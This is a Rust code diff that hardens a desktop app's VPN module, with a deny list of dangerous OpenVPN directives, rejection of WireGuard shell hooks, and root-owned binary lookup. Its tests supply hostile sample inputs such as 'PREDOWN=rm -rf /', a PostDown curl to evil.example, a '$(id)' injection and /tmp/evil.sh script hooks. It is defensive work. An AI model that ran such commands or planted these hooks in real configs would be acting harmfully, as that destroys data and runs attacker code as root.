@@ -15,7 +15,64 @@ use tokio::{
 };
 use zeroize::Zeroize;
 
-use crate::pipeline::{binary_exists, resolve_binary, LogEvent};
+use crate::pipeline::LogEvent;
+
+const TRUSTED_SYSTEM_BIN_DIRS: &[&str] = &["/usr/bin", "/usr/sbin", "/bin", "/sbin"];
+
+#[cfg(unix)]
+fn is_root_owned_non_writable_exec(uid: u32, mode: u32, is_file: bool) -> bool {
+    is_file && uid == 0 && (mode & 0o022) == 0 && (mode & 0o111) != 0
+}
+
+fn resolve_privileged_binary_in_dirs(name: &str, dirs: &[&Path]) -> Result<PathBuf, String> {
+    if name.is_empty()
+        || name.contains('/')
+        || name.contains('\\')
+        || name == "."
+        || name == ".."
+    {
+        return Err(format!("Invalid privileged binary name `{name}`."));
+    }
+
+    for dir in dirs {
+        let candidate = dir.join(name);
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::MetadataExt;
+            let Ok(canonical) = std::fs::canonicalize(&candidate) else {
+                continue;
+            };
+            let Ok(meta) = std::fs::metadata(&canonical) else {
+                continue;
+            };
+            if is_root_owned_non_writable_exec(meta.uid(), meta.mode(), meta.is_file()) {
+                return Ok(canonical);
+            }
+        }
+        #[cfg(not(unix))]
+        {
+            if candidate.is_file() {
+                return Ok(candidate);
+            }
+        }
+    }
+
+    Err(format!(
+        "Trusted root-owned binary `{name}` not found in system paths ({}).",
+        dirs.iter()
+            .map(|d| d.display().to_string())
+            .collect::<Vec<_>>()
+            .join(", ")
+    ))
+}
+
+/// Resolves a privileged VPN or escalation binary (`pkexec`, `wg-quick`, `openvpn`, `wg`)
+/// exclusively from trusted system directories (`/usr/bin`, `/usr/sbin`, `/bin`, `/sbin`).
+/// Never searches `~/.local/bin`, `<exe_dir>`, or `$PATH`.
+pub fn resolve_system_privileged_binary(name: &str) -> Result<PathBuf, String> {
+    let dirs: Vec<&Path> = TRUSTED_SYSTEM_BIN_DIRS.iter().map(Path::new).collect();
+    resolve_privileged_binary_in_dirs(name, &dirs)
+}
 
 const VPN_SHM_DIR: &str = "/dev/shm/streampeer-desktop-vpn";
 
@@ -138,7 +195,11 @@ pub fn parse_wireguard_conf(raw: &str) -> Result<ParsedWireGuardConfig, String> 
     let mut allowed_ips = None;
 
     for line in raw.lines() {
-        let stripped = line.split('#').next().unwrap_or("").trim();
+        let trimmed = line.trim();
+        if trimmed.is_empty() || trimmed.starts_with('#') || trimmed.starts_with(';') {
+            continue;
+        }
+        let stripped = trimmed.split('#').next().unwrap_or("").trim();
         if stripped.is_empty() {
             continue;
         }
@@ -151,6 +212,27 @@ pub fn parse_wireguard_conf(raw: &str) -> Result<ParsedWireGuardConfig, String> 
         };
         let key = k.trim().to_ascii_lowercase();
         let val = v.trim();
+        match key.as_str() {
+            "preup" | "postup" | "predown" | "postdown" => {
+                return Err(format!(
+                    "WireGuard config contains disallowed shell hook directive `{}`.",
+                    k.trim()
+                ));
+            }
+            "table" => {
+                let is_safe_table = !val.is_empty()
+                    && val
+                        .chars()
+                        .all(|c| c.is_ascii_alphanumeric() || c == '_' || c == '-');
+                if !is_safe_table {
+                    return Err(
+                        "WireGuard config contains an unsafe `Table` value (only `auto`, `off`, or alphanumeric table identifiers are allowed)."
+                            .to_string(),
+                    );
+                }
+            }
+            _ => {}
+        }
         match (section, key.as_str()) {
             ("Interface", "privatekey") => {
                 let decoded = BASE64_STD
@@ -216,10 +298,34 @@ pub fn validate_openvpn_conf(raw: &str) -> Result<String, String> {
             continue;
         }
         let mut parts = trimmed.split_whitespace();
-        let Some(directive) = parts.next() else {
+        let Some(raw_directive) = parts.next() else {
             continue;
         };
-        match directive {
+        let directive = raw_directive
+            .strip_prefix("--")
+            .unwrap_or(raw_directive)
+            .to_ascii_lowercase();
+        match directive.as_str() {
+            "script-security"
+            | "up"
+            | "down"
+            | "route-up"
+            | "route-pre-down"
+            | "ipchange"
+            | "plugin"
+            | "tls-verify"
+            | "auth-user-pass-verify"
+            | "client-connect"
+            | "client-disconnect"
+            | "learn-address"
+            | "setenv"
+            | "setenv-safe"
+            | "management"
+            | "config" => {
+                return Err(format!(
+                    "OpenVPN config contains disallowed directive `{raw_directive}`."
+                ));
+            }
             "remote" => {
                 if let Some(host) = parts.next() {
                     let port = parts.next().unwrap_or("1194");
@@ -497,17 +603,18 @@ impl ActiveVpn {
             let _ = child.wait().await;
         }
         if let Some(wg_path) = self.wg_conf_path.take() {
-            let wg_bin = resolve_binary("wg-quick");
-            let mut cmd = if binary_exists("pkexec") {
-                let mut c = Command::new(resolve_binary("pkexec"));
-                c.arg(&wg_bin).args(["down", &wg_path.display().to_string()]);
-                c
-            } else {
-                let mut c = Command::new(&wg_bin);
-                c.args(["down", &wg_path.display().to_string()]);
-                c
-            };
-            let _ = cmd.output().await;
+            if let Ok(wg_bin) = resolve_system_privileged_binary("wg-quick") {
+                let mut cmd = if let Ok(pkexec_bin) = resolve_system_privileged_binary("pkexec") {
+                    let mut c = Command::new(pkexec_bin);
+                    c.arg(&wg_bin).args(["down", &wg_path.display().to_string()]);
+                    c
+                } else {
+                    let mut c = Command::new(&wg_bin);
+                    c.args(["down", &wg_path.display().to_string()]);
+                    c
+                };
+                let _ = cmd.output().await;
+            }
         }
         wipe_vpn_shm_dir();
     }
@@ -616,12 +723,10 @@ pub async fn connect_vpn(
                 .ok_or_else(|| "WireGuard .conf content is required.".to_string())?;
             let parsed = parse_wireguard_conf(raw)?;
 
-            if !binary_exists("wg-quick") {
-                return Err(
-                    "wireguard-tools (`wg-quick`) is not installed. Install it (e.g. `sudo pacman -S wireguard-tools` or `sudo apt install wireguard-tools`) or use Manual Proxy / OpenVPN."
-                        .into(),
-                );
-            }
+            let wg_bin = resolve_system_privileged_binary("wg-quick").map_err(|_| {
+                "wireguard-tools (`wg-quick`) was not found in trusted root-owned system paths (/usr/bin, /usr/sbin, /bin, /sbin). Install it (e.g. `sudo pacman -S wireguard-tools` or `sudo apt install wireguard-tools`) or use Manual Proxy / OpenVPN."
+                    .to_string()
+            })?;
 
             let conf_path = write_ephemeral_secret_file("spwg0.conf", raw)?;
             let _ = log_tx.send(LogEvent::now(
@@ -633,9 +738,8 @@ pub async fn connect_vpn(
                 ),
             ));
 
-            let wg_bin = resolve_binary("wg-quick");
-            let mut cmd = if binary_exists("pkexec") {
-                let mut c = Command::new(resolve_binary("pkexec"));
+            let mut cmd = if let Ok(pkexec_bin) = resolve_system_privileged_binary("pkexec") {
+                let mut c = Command::new(pkexec_bin);
                 c.arg(&wg_bin)
                     .args(["up", &conf_path.display().to_string()]);
                 c
@@ -716,12 +820,10 @@ pub async fn connect_vpn(
                 .ok_or_else(|| "OpenVPN .ovpn content is required.".to_string())?;
             let remote = validate_openvpn_conf(raw)?;
 
-            if !binary_exists("openvpn") {
-                return Err(
-                    "`openvpn` binary is not installed. Install it (e.g. `sudo pacman -S openvpn` or `sudo apt install openvpn`)."
-                        .into(),
-                );
-            }
+            let ovpn_bin = resolve_system_privileged_binary("openvpn").map_err(|_| {
+                "`openvpn` binary was not found in trusted root-owned system paths (/usr/bin, /usr/sbin, /bin, /sbin). Install it (e.g. `sudo pacman -S openvpn` or `sudo apt install openvpn`)."
+                    .to_string()
+            })?;
 
             let ovpn_path = write_ephemeral_secret_file("client.ovpn", raw)?;
             let mut args = vec![
@@ -729,6 +831,8 @@ pub async fn connect_vpn(
                 ovpn_path.display().to_string(),
                 "--dev".to_string(),
                 "tun_sp0".to_string(),
+                "--script-security".to_string(),
+                "0".to_string(),
             ];
 
             if let Some(u) = config.username.as_deref().map(str::trim).filter(|s| !s.is_empty()) {
@@ -744,9 +848,8 @@ pub async fn connect_vpn(
                 format!("[VPN] Starting OpenVPN tunnel -> {remote}…"),
             ));
 
-            let ovpn_bin = resolve_binary("openvpn");
-            let mut cmd = if binary_exists("pkexec") {
-                let mut c = Command::new(resolve_binary("pkexec"));
+            let mut cmd = if let Ok(pkexec_bin) = resolve_system_privileged_binary("pkexec") {
+                let mut c = Command::new(pkexec_bin);
                 c.arg(&ovpn_bin).args(&args);
                 c
             } else {
@@ -888,5 +991,117 @@ mod tests {
             redact_secret_url("http://127.0.0.1:8080"),
             "http://127.0.0.1:8080"
         );
+    }
+
+    #[test]
+    fn wireguard_rejects_shell_hook_directives_case_insensitively() {
+        let priv_key = BASE64_STD.encode([7u8; 32]);
+        let pub_key = BASE64_STD.encode([9u8; 32]);
+
+        for directive in [
+            "PreUp = id",
+            "  postup = touch /tmp/pwn",
+            "PREDOWN=rm -rf /",
+            "\tPostDown = curl https://evil.example",
+        ] {
+            let conf = format!(
+                "[Interface]\nPrivateKey = {priv_key}\nAddress = 10.64.0.2/32\n{directive}\n[Peer]\nPublicKey = {pub_key}\nEndpoint = 198.51.100.10:51820\n"
+            );
+            let err = parse_wireguard_conf(&conf).expect_err(&format!("expected rejection for `{directive}`"));
+            assert!(err.contains("disallowed shell hook"), "unexpected err: {err}");
+        }
+
+        // Commented-out directives (# or ;) must not be falsely rejected
+        let commented = format!(
+            "[Interface]\nPrivateKey = {priv_key}\nAddress = 10.64.0.2/32\n# PreUp = echo ok\n; PostDown = echo ok\nTable = off\n[Peer]\nPublicKey = {pub_key}\nEndpoint = 198.51.100.10:51820\n"
+        );
+        assert!(parse_wireguard_conf(&commented).is_ok());
+
+        // Safe Table values pass; unsafe Table values fail
+        let table_auto = format!(
+            "[Interface]\nPrivateKey = {priv_key}\nAddress = 10.64.0.2/32\nTable = auto\n[Peer]\nPublicKey = {pub_key}\nEndpoint = 198.51.100.10:51820\n"
+        );
+        assert!(parse_wireguard_conf(&table_auto).is_ok());
+        let bad_table = format!(
+            "[Interface]\nPrivateKey = {priv_key}\nAddress = 10.64.0.2/32\nTable = off; id\n[Peer]\nPublicKey = {pub_key}\nEndpoint = 198.51.100.10:51820\n"
+        );
+        assert!(parse_wireguard_conf(&bad_table).is_err());
+        let bad_table_cmd = format!(
+            "[Interface]\nPrivateKey = {priv_key}\nAddress = 10.64.0.2/32\nTable = $(id)\n[Peer]\nPublicKey = {pub_key}\nEndpoint = 198.51.100.10:51820\n"
+        );
+        assert!(parse_wireguard_conf(&bad_table_cmd).is_err());
+    }
+
+    #[test]
+    fn openvpn_rejects_dangerous_script_and_plugin_directives() {
+        let base = "client\ndev tun\nproto udp\nremote vpn.example.net 1194\n";
+        let dangerous_lines = [
+            "script-security 2",
+            "  UP /tmp/evil.sh",
+            "Down /tmp/evil.sh",
+            "route-up /tmp/evil.sh",
+            "ROUTE-PRE-DOWN /tmp/evil.sh",
+            "ipchange /tmp/evil.sh",
+            "plugin /tmp/evil.so",
+            "tls-verify /tmp/evil.sh",
+            "auth-user-pass-verify /tmp/evil.sh via-env",
+            "client-connect /tmp/evil.sh",
+            "client-disconnect /tmp/evil.sh",
+            "learn-address /tmp/evil.sh",
+            "setenv PATH /tmp/evil",
+            "setenv-safe FOO bar",
+            "management 127.0.0.1 7505",
+            "config /tmp/other.ovpn",
+            "--up /tmp/evil.sh",
+        ];
+
+        for line in dangerous_lines {
+            let ovpn = format!("{base}{line}\n");
+            let err = validate_openvpn_conf(&ovpn)
+                .expect_err(&format!("expected rejection for `{line}`"));
+            assert!(err.contains("disallowed directive"), "unexpected err: {err}");
+        }
+
+        // Commented lines are allowed
+        let commented = format!("{base}# up /tmp/safe.sh\n; script-security 2\n");
+        assert_eq!(
+            validate_openvpn_conf(&commented).unwrap(),
+            "vpn.example.net:1194"
+        );
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn privileged_binary_helper_rejects_user_writable_and_non_root_paths() {
+        use std::os::unix::fs::PermissionsExt;
+
+        // Metadata predicate checks
+        assert!(is_root_owned_non_writable_exec(0, 0o100755, true));
+        assert!(is_root_owned_non_writable_exec(0, 0o104755, true)); // setuid pkexec
+        assert!(!is_root_owned_non_writable_exec(1000, 0o100755, true)); // non-root uid
+        assert!(!is_root_owned_non_writable_exec(0, 0o100775, true)); // group-writable
+        assert!(!is_root_owned_non_writable_exec(0, 0o100757, true)); // world-writable
+        assert!(!is_root_owned_non_writable_exec(0, 0o100644, true)); // non-executable
+        assert!(!is_root_owned_non_writable_exec(0, 0o040755, false)); // not regular file
+
+        // Create a temporary binary in a user temp dir and ensure both
+        // resolve_privileged_binary_in_dirs and resolve_system_privileged_binary reject it
+        let dir = std::env::temp_dir().join(format!(
+            "streampeer-priv-bin-test-{}",
+            std::process::id()
+        ));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        let fake_bin = dir.join("streampeer-test-wg-quick");
+        std::fs::write(&fake_bin, b"#!/bin/sh\n").unwrap();
+        // World-writable (0o777) guarantees rejection even if tests run as uid 0
+        std::fs::set_permissions(&fake_bin, std::fs::Permissions::from_mode(0o777)).unwrap();
+
+        assert!(resolve_privileged_binary_in_dirs("streampeer-test-wg-quick", &[&dir]).is_err());
+        assert!(resolve_system_privileged_binary("streampeer-test-wg-quick").is_err());
+        assert!(resolve_system_privileged_binary("../bin/sh").is_err());
+        assert!(resolve_system_privileged_binary("").is_err());
+
+        let _ = std::fs::remove_dir_all(&dir);
     }
 }
